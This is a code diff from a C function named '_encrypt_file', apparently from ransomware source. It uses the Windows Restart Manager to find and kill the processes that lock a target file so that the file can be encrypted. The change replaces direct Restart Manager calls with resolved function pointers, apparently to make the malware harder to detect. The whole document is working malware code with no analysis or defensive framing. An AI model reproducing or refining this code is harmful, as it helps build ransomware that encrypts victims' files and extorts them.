@@ -267,13 +267,13 @@ void _encrypt_file(WCHAR* filePath) {
                 WCHAR szSessionKey[CCH_RM_SESSION_KEY + 1];
                 _memset(szSessionKey, 0, sizeof(szSessionKey));
 
-                if (dwError = RmStartSession(&dwSession, 0, szSessionKey) == ERROR_SUCCESS) {
-                    if (dwError = RmRegisterResources(dwSession, 1, (LPCWSTR*)&filePath, 0, NULL, 0, NULL) == ERROR_SUCCESS) {
+                if (dwError = pRmStartSession(&dwSession, 0, szSessionKey) == ERROR_SUCCESS) {
+                    if (dwError = pRmRegisterResources(dwSession, 1, (LPCWSTR*)&filePath, 0, NULL, 0, NULL) == ERROR_SUCCESS) {
                         DWORD dwReason;
                         UINT nProcInfoNeeded;
                         UINT nProcInfo = 10;
                         RM_PROCESS_INFO rgpi[10];
-                        if (dwError = RmGetList(dwSession, &nProcInfoNeeded, &nProcInfo, rgpi, &dwReason) == ERROR_SUCCESS) {
+                        if (dwError = pRmGetList(dwSession, &nProcInfoNeeded, &nProcInfo, rgpi, &dwReason) == ERROR_SUCCESS) {
                             for (UINT i = 0; i < nProcInfo; i++) {
                                 if (rgpi[i].ApplicationType != RmExplorer && rgpi[i].ApplicationType != RmCritical && GetCurrentProcessId() != rgpi[i].Process.dwProcessId) {
                                     HANDLE hProcess = OpenProcess(SYNCHRONIZE | PROCESS_TERMINATE, 0, rgpi[i].Process.dwProcessId);
@@ -300,7 +300,7 @@ void _encrypt_file(WCHAR* filePath) {
                             char* strTo = (char*)_halloc(size_needed);
                             WideCharToMultiByte(CP_UTF8, 0, filePath, (int)lstrlenW(filePath), strTo, size_needed, NULL, NULL);
 
-                            _dbg_report("Can't RmGetList", strTo, dwError);
+                            _dbg_report("Can't pRmGetList", strTo, dwError);
 
                             _hfree(strTo);
                         }
@@ -310,11 +310,11 @@ void _encrypt_file(WCHAR* filePath) {
                         char* strTo = (char*)_halloc(size_needed);
                         WideCharToMultiByte(CP_UTF8, 0, filePath, (int)lstrlenW(filePath), strTo, size_needed, NULL, NULL);
 
-                        _dbg_report("Can't RmRegisterResources", strTo, dwError);
+                        _dbg_report("Can't pRmRegisterResources", strTo, dwError);
 
                         _hfree(strTo);
                     }
-                    RmEndSession(dwSession);
+                    pRmEndSession(dwSession);
 
                     tryToUnlock = FALSE;
                     goto retry;
@@ -324,7 +324,7 @@ void _encrypt_file(WCHAR* filePath) {
                     char* strTo = (char*)_halloc(size_needed);
                     WideCharToMultiByte(CP_UTF8, 0, filePath, (int)lstrlenW(filePath), strTo, size_needed, NULL, NULL);
 
-                    _dbg_report("Can't RmStartSession", strTo, dwError);
+                    _dbg_report("Can't pRmStartSession", strTo, dwError);
 
                     _hfree(strTo);
                 }
